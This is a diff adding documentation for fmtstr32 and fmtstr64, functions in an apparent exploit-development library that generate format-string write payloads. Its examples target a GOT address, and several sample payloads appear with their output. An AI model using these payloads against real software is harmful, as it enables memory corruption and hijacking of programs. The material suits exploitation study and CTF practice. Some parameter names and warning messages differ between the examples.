@@ -1,0 +1,66 @@
+# `roppy.libformatstr.core` - Create Format String Payload
+
+The `roppy.libformatstr.core` helps you in creating format string payloads with hassle, it is based on Hellman's libformatstr. 
+
+### `fmtstr32(offset: int, writes: dict, start_len: int, pad: int)`
+
+This will create a payload for 32 bit architecture binaries, writes are the dict values, with key being the address to overwrite and value being the contents to overwrite the key with.
+
+* `offset`    : The write offset
+* `writes`    : Dictionary object containing the address and values.
+* `start_len` : The starting length at which the payload will be sent.
+* `pad_len`   : The padding length for payload
+
+```py
+>>> from roppy import *
+>>> got = 0x601018
+>>> write = 0x1337
+>>> offset = 7
+>>> fmtstr32(offset, {got: write})
+Warning: Can't avoid null byte at address 0x601018
+Warning: Payload contains NULL bytes.
+b'%4919c%10$nA\x18\x10`\x00'
+
+>>> fmtstr32(offset, {got: write}, start_len=12, pad=10)
+[WARN] Can't avoid null byte at address 0x601018
+[WARN] Payload contains NULL bytes.
+b'%4907c%10$nAAA\x18\x10`\x00'
+>>> fmtstr32(offset, {got: write}, start_len=12, pad=20)
+[WARN] Can't avoid null byte at address 0x601018
+[WARN] Payload contains NULL bytes.
+b'%4907c%10$nA\x18\x10`\x00'
+
+```
+
+### `fmtstr64(offset: int, writes: dict, start_len: int, pad: int)`
+
+This will create a payload for 64 bit architecture binaries, writes are the dict values, with key being the address to overwrite and value being the contents to overwrite the key with.
+
+* `offset`    : The write offset
+* `writes`    : Dictionary object containing the address and values.
+* `start_len` : The starting length at which the payload will be sent.
+* `pad_len`   : The padding length for payload
+
+```py
+>>> from roppy import *
+>>> got = 0x601018
+>>> write = 0x1337
+>>> offset = 7
+>>> fmtstr64(offset, {got: write})
+Warning: Can't avoid null byte at address 0x601018
+Warning: Payload contains NULL bytes.
+b'%4919c%9$nAAAAAA\x18\x10`\x00\x00\x00\x00\x00'
+>>> fmtstr64(offset, {got: write}, start_len=12, pad=20)
+[WARN] Can't avoid null byte at address 0x601018
+[WARN] Payload contains NULL bytes.
+b'%4907c%8$nAA\x18\x10`\x00\x00\x00\x00\x00'
+>>> fmtstr64(offset, {got: write}, start_len=12, pad=40)
+[WARN] Can't avoid null byte at address 0x601018
+[WARN] Payload contains NULL bytes.
+b'%4907c%9$nAAAAAA\x18\x10`\x00\x00\x00\x00\x00'
+>>> fmtstr64(offset, {got: write}, start_len=14, pad=40)
+[WARN] Can't avoid null byte at address 0x601018
+[WARN] Payload contains NULL bytes.
+b'%4905c%9$nAAAAAA\x18\x10`\x00\x00\x00\x00\x00'
+```
+
